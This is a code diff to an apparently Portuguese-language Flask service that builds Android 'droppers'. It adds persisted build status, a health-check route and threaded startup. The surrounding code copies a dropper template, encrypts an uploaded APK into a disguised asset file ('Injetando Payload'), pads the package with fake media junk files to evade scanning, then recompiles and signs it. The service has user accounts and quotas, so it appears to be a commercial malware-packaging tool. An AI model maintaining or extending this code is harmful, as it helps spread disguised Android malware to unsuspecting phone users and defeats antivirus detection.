@@ -278,6 +278,31 @@ APKTOOL_JAR = os.path.join(BASE_DIR, "apktool.jar")
 SEED = 276813
 BUILD_STATUS = {}
 
+def set_build_status(build_id, info):
+    """Atualiza o status em memória E persiste em uploads/.build_status/<id>.json.
+    Sem isso, um restart da instância (503 'no healthy upstream') zerava o
+    BUILD_STATUS e o /status voltava 'Desconhecido' pra sempre, com o polling
+    rodando em loop. O arquivo sobrevive ao restart."""
+    BUILD_STATUS[build_id] = info
+    try:
+        d = os.path.join(app.config['UPLOAD_FOLDER'], '.build_status')
+        os.makedirs(d, exist_ok=True)
+        with open(os.path.join(d, build_id + '.json'), 'w', encoding='utf-8') as f:
+            json.dump(info, f, ensure_ascii=False)
+    except Exception as e:
+        print(f"[build_status] persist falhou {build_id}: {e}")
+
+def get_build_status(build_id):
+    if build_id in BUILD_STATUS:
+        return BUILD_STATUS[build_id]
+    try:
+        with open(os.path.join(app.config['UPLOAD_FOLDER'], '.build_status', build_id + '.json'), encoding='utf-8') as f:
+            info = json.load(f)
+        BUILD_STATUS[build_id] = info
+        return info
+    except Exception:
+        return {"status": "Desconhecido", "progress": 0}
+
 # --- TOOLCHAIN RESOLUTION (java/keytool/apksigner sem depender do PATH) ---
 # A esteira chama `java -jar apktool.jar` pelado. Em máquinas onde o JDK não está
 # no PATH (ex: Windows com JDKs só em ~/.jdks — e o INICIAR_PROJETO.bat não arruma
@@ -2178,7 +2203,7 @@ def apply_install_html_metadata(dropper_work, app_name, custom_icon_path=None, i
 def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_path=None, interface_config=None, host_url=None):
     try:
         add_build_history(username, custom_app_name, "processando", build_id)
-        BUILD_STATUS[build_id] = {"status": "Extraindo APK...", "progress": 15}
+        set_build_status(build_id, {"status": "Extraindo APK...", "progress": 15})
         user_apk_extracted = os.path.join(app.config['UPLOAD_FOLDER'], f"{build_id}_extracted")
         if os.path.exists(user_apk_extracted): shutil.rmtree(user_apk_extracted)
         os.makedirs(user_apk_extracted, exist_ok=True)
@@ -2192,7 +2217,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
                     except: pass
         
         if not os.path.exists(os.path.join(user_apk_extracted, "AndroidManifest.xml")):
-            BUILD_STATUS[build_id] = {"status": "Extraindo via Apktool...", "progress": 20}
+            set_build_status(build_id, {"status": "Extraindo via Apktool...", "progress": 20})
             try:
                 s_apktool = get_short_path_name(APKTOOL_JAR)
                 s_user_apk = get_short_path_name(user_apk_path)
@@ -2202,7 +2227,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
             except:
                 subprocess.run(f'"{JAVA_BIN}" -Dfile.encoding=utf-8 -jar "{APKTOOL_JAR}" d "{user_apk_path}" -o "{user_apk_extracted}" -f', shell=True)
 
-        BUILD_STATUS[build_id] = {"status": "Preparando Dropper", "progress": 30}
+        set_build_status(build_id, {"status": "Preparando Dropper", "progress": 30})
         dropper_work = os.path.join(app.config['UPLOAD_FOLDER'], f"{build_id}_dropper")
         if os.path.exists(dropper_work): shutil.rmtree(dropper_work)
         shutil.copytree(DROPPER_TEMPLATE, dropper_work)
@@ -2359,7 +2384,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
                             with open(file_path, 'w', encoding='utf-8') as f: f.write(new_content)
                     except: pass
         
-        BUILD_STATUS[build_id] = {"status": "Injetando Payload", "progress": 60}
+        set_build_status(build_id, {"status": "Injetando Payload", "progress": 60})
         with open(user_apk_path, "rb") as f: data = f.read()
         encrypted = b"\x00" * 16 + encrypt_lcg(data, SEED)
         payload_path = os.path.join(dropper_work, "assets/dbliqgnjl.dat")
@@ -2367,14 +2392,14 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
         with open(payload_path, "wb") as f: f.write(encrypted)
         
         if interface_config.get("junk_bloating"):
-            BUILD_STATUS[build_id] = {"status": "Injetando Arquivos de Lixo...", "progress": 70}
+            set_build_status(build_id, {"status": "Injetando Arquivos de Lixo...", "progress": 70})
             assets_dir = os.path.join(dropper_work, "assets")
             os.makedirs(assets_dir, exist_ok=True)
             generate_junk_file(os.path.join(assets_dir, "background_highres.png"), 20 * 1024 * 1024, b'\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR')
             generate_junk_file(os.path.join(assets_dir, "audio_effect_long.mp3"), 15 * 1024 * 1024, b'ID3\x03\x00\x00\x00\x00\x00\x00')
             generate_junk_file(os.path.join(assets_dir, "intro_video.mp4"), 20 * 1024 * 1024, b'\x00\x00\x00\x18ftypmp42\x00\x00\x00\x00mp42isom')
             
-        BUILD_STATUS[build_id] = {"status": "Compilando APK", "progress": 80}
+        set_build_status(build_id, {"status": "Compilando APK", "progress": 80})
         unsigned_apk = os.path.join(app.config['OUTPUT_FOLDER'], f"{build_id}_unsigned.apk")
         
         if not os.path.exists(APKTOOL_JAR):
@@ -2404,7 +2429,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
             if not os.path.exists(unsigned_apk):
                 raise Exception(f"Erro na compilação: {res_b.stderr}")
         
-        BUILD_STATUS[build_id] = {"status": "Assinando APK", "progress": 90}
+        set_build_status(build_id, {"status": "Assinando APK", "progress": 90})
         output_dir = os.path.join(app.config['OUTPUT_FOLDER'], build_id)
         os.makedirs(output_dir, exist_ok=True)
         
@@ -2459,14 +2484,14 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
         # já aconteceu — sem corrida entre o status virar 100 e os artefatos de
         # trabalho sumirem (o proof de 09:31 pegou exatamente essa janela).
         _prune_build(build_id)
-        BUILD_STATUS[build_id] = {"status": "Concluido", "progress": 100, "output_file": final_name}
+        set_build_status(build_id, {"status": "Concluido", "progress": 100, "output_file": final_name})
         add_build_history(username, custom_app_name, "concluido", build_id, final_name)
         add_history(username, "Build APK", f"App: {app_name}")
         
     except Exception as e:
         error_msg = str(e)
         print(f"ERRO NO BUILD {build_id}: {error_msg}")
-        BUILD_STATUS[build_id] = {"status": f"Erro: {error_msg[:50]}...", "progress": 0, "error": True}
+        set_build_status(build_id, {"status": f"Erro: {error_msg[:50]}...", "progress": 0, "error": True})
         add_build_history(username, custom_app_name, "erro", build_id)
         _prune_build(build_id)
 
@@ -2617,6 +2642,10 @@ def check_session():
 
         return jsonify({"logged_in": True, "username": username, "role": user.get('role', 'operator'), "is_vip": is_user_vip(user)})
     return jsonify({"logged_in": False})
+
+@app.route('/healthz')
+def healthz():
+    return jsonify({"ok": True}), 200
 
 @app.route('/')
 def public_root():
@@ -4030,6 +4059,7 @@ def upload_apk():
     increment_daily_apk_count(session['username'])
     
     host_url = request.host_url.rstrip('/')
+    set_build_status(build_id, {"status": "Iniciando processamento...", "progress": 5})
     thread = threading.Thread(target=process_apk, args=(build_id, filepath, app_name, session['username'], icon_path, interface_config, host_url))
     thread.daemon = True
     thread.start()
@@ -4037,7 +4067,7 @@ def upload_apk():
 
 @app.route('/status/<build_id>')
 def status(build_id):
-    return jsonify(BUILD_STATUS.get(build_id, {"status": "Desconhecido", "progress": 0}))
+    return jsonify(get_build_status(build_id))
 
 @app.route('/api/vpn-flows', methods=['POST'])
 def vpn_flows():
@@ -8679,15 +8709,15 @@ if __name__ == '__main__':
     try:
         print("Tentando iniciar no IP 0.0.0.0 na porta 8088...")
         sys.stdout.flush()
-        app.run(debug=False, host='0.0.0.0', port=8088)
+        app.run(debug=False, host='0.0.0.0', port=8088, threaded=True, processes=1)
     except BaseException as e:
         print(f"Erro ao ligar no IP 0.0.0.0 na porta 80: {e}")
         print("Tentando iniciar no IP 0.0.0.0 (todas as interfaces) na porta 8088...")
         sys.stdout.flush()
         try:
-            app.run(debug=False, host='0.0.0.0', port=8088)
+            app.run(debug=False, host='0.0.0.0', port=8088, threaded=True, processes=1)
         except BaseException as e2:
             print(f"Erro ao ligar na porta 8088: {e2}")
             print("Iniciando no IP 0.0.0.0 na porta padrão 5000...")
             sys.stdout.flush()
-            app.run(debug=False, host='0.0.0.0', port=8088)
+            app.run(debug=False, host='0.0.0.0', port=8088, threaded=True, processes=1)
